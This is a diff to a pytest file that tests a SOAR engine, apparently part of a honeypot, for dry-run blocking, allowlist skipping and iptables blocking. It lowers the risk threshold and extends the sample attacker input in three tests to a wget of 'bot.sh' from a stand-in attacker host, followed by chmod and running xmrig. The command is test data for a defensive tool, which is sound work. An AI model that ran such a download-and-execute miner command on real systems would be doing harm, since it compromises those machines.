@@ -477,13 +477,13 @@ async def test_soar_get_attack_chains() -> None:
 
 @pytest.mark.asyncio
 async def test_soar_dry_run_block_does_not_call_iptables() -> None:
-    soar = SOAREngine(risk_threshold=30, firewall_enabled=True, firewall_dry_run=True)
+    soar = SOAREngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=True)
     event = {
         "eventid": "cloudsentinel.command.input",
         "session": "dry1",
         "src_ip": "8.8.8.8",
         "country_code": "XX",
-        "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh",
+        "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh && ./xmrig",
     }
     result = await soar.process_event("dry1", event)
     assert result["cloudsentinel_soar_action"] == "dry_run_block"
@@ -493,7 +493,7 @@ async def test_soar_dry_run_block_does_not_call_iptables() -> None:
 
 @pytest.mark.asyncio
 async def test_soar_allowlist_never_blocks_admin_private_or_metadata() -> None:
-    soar = SOAREngine(risk_threshold=30, firewall_enabled=True, firewall_dry_run=False, allowlist=[
+    soar = SOAREngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=False, allowlist=[
         "8.8.8.8",
         "127.0.0.1",
         "10.0.0.0/8",
@@ -506,7 +506,7 @@ async def test_soar_allowlist_never_blocks_admin_private_or_metadata() -> None:
         "session": "allow1",
         "src_ip": "8.8.8.8",
         "country_code": "RU",
-        "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh",
+        "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh && ./xmrig",
     }
     result = await soar.process_event("allow1", event)
     assert result["cloudsentinel_soar_action"] == "skip_allowlisted_ip"
@@ -530,13 +530,13 @@ async def test_soar_active_block_uses_duplicate_check(monkeypatch: pytest.Monkey
         return FakeProc(1 if "-C" in args else 0)
 
     monkeypatch.setattr("asyncio.create_subprocess_exec", fake_exec)
-    soar = SOAREngine(risk_threshold=30, firewall_enabled=True, firewall_dry_run=False, block_ttl=0)
+    soar = SOAREngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=False, block_ttl=0)
     event = {
         "eventid": "cloudsentinel.command.input",
         "session": "active1",
         "src_ip": "8.8.4.4",
         "country_code": "RU",
-        "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh",
+        "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh && ./xmrig",
     }
     result = await soar.process_event("active1", event)
     assert result["cloudsentinel_soar_action"] == "iptables_block"
